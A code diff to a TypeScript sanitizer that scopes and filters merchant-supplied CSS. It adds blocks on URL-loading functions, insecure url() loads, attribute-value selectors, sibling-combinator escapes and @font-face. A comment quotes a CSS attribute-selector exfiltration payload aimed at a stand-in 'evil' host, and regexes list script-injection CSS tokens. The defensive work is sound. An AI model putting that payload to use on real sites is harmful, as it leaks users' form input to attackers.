@@ -116,8 +116,17 @@ function declarationBlocked(d: string): boolean {
   const lower = cssProbe(d).trim();
   if (/expression\s*\(|javascript:|vbscript:|-moz-binding|behavior\s*:/.test(lower)) return true;
   if (/^position\s*:\s*fixed\b/.test(lower)) return true; // no viewport overlay / clickjacking
+  // No stacking above platform chrome (cart drawer/modals) from a section.
+  const z = /^z-index\s*:\s*(-?\d+)/.exec(lower);
+  if (z && Number(z[1]) > 10) return true;
+  // No CSS function that loads a URL without url() (exfiltration/tracking).
+  if (/image-set\s*\(|cross-fade\s*\(|element\s*\(|paint\s*\(/.test(lower)) return true;
   for (const url of lower.matchAll(/url\s*\(\s*['"]?\s*([^'")]+)/g)) {
-    if (!safeUrl(url[1], { image: true })) return true;
+    const u = url[1].trim();
+    // https / same-origin / data:image only — no http or protocol-relative
+    // loads from merchant CSS (mixed content + exfiltration channel).
+    if (/^(http:|\/\/)/.test(u)) return true;
+    if (!safeUrl(u, { image: true })) return true;
   }
   return false;
 }
@@ -270,14 +279,25 @@ function splitTopLevel(s: string, delim: string): string[] {
   return parts;
 }
 
+const NEVER = (scope: string) => `.${scope} :not(*)`;
 function scopeSelector(sel: string, scope: string): string {
   const s = sel.trim();
   if (!s) return s;
+  // Attribute-value selectors + url() backgrounds are the classic CSS
+  // exfiltration channel ([value^=a]{background:url(//evil/?a)}). Presence
+  // selectors stay; any value test drops the whole selector.
+  if (/\[[^\]]*[~|^$*]?=/.test(s)) return NEVER(scope);
   if (s === ':root' || s === 'html' || s === 'body' || s === ':host' || s === '&') return `.${scope}`;
-  if (s.startsWith(`.${scope}`) && /[\s>+~.:#[]/.test(s[scope.length + 1] || ' ')) return s; // already scoped (re-save)
+  if (s.startsWith(`.${scope}`) && /[\s>+~.:#[]/.test(s[scope.length + 1] || ' ')) {
+    if (new RegExp(`^\\.${scope}(?![\\w-])[^\\s>+~]*\\s*[~+]`).test(s)) return NEVER(scope);
+    return s; // already scoped (re-save)
+  }
   if (/^(html|body)(?=[\s>+~.:#[])/.test(s)) return s.replace(/^(html|body)/, `.${scope}`);
-  if (s.startsWith('&')) return `.${scope}${s.slice(1)}`;
-  return `.${scope} ${s}`;
+  const scoped = s.startsWith('&') ? `.${scope}${s.slice(1)}` : `.${scope} ${s}`;
+  // Sibling escape: `.sv-x ~ *` / `& + footer` would style elements OUTSIDE
+  // the section. Only descendant/child combinators may leave the scope root.
+  if (new RegExp(`^\\.${scope}(?![\\w-])[^\\s>+~]*\\s*[~+]`).test(scoped)) return NEVER(scope);
+  return scoped;
 }
 
 function cleanDeclarations(body: string, keyframes: Map<string, string>): string {
@@ -356,10 +376,9 @@ function scopeRules(css: string, scope: string, keyframes: Map<string, string>):
       out.push(`${prelude}{${scopeRules(body, scope, keyframes)}}`);
       continue;
     }
-    if (/^@font-face\b/i.test(prelude)) {
-      out.push(`@font-face{${cleanDeclarations(body, keyframes)}}`);
-      continue;
-    }
+    // @font-face dropped: merchant CSS must not load external font files
+    // (tracking / CSP bypass). Platform fonts come from the theme picker.
+    if (/^@font-face\b/i.test(prelude)) continue;
     if (prelude.startsWith('@')) continue; // unknown at-rule with block: drop
     const selectors = splitTopLevel(prelude, ',').map(s => scopeSelector(s, scope)).join(', ');
     out.push(`${selectors}{${cleanDeclarations(body, keyframes)}}`);
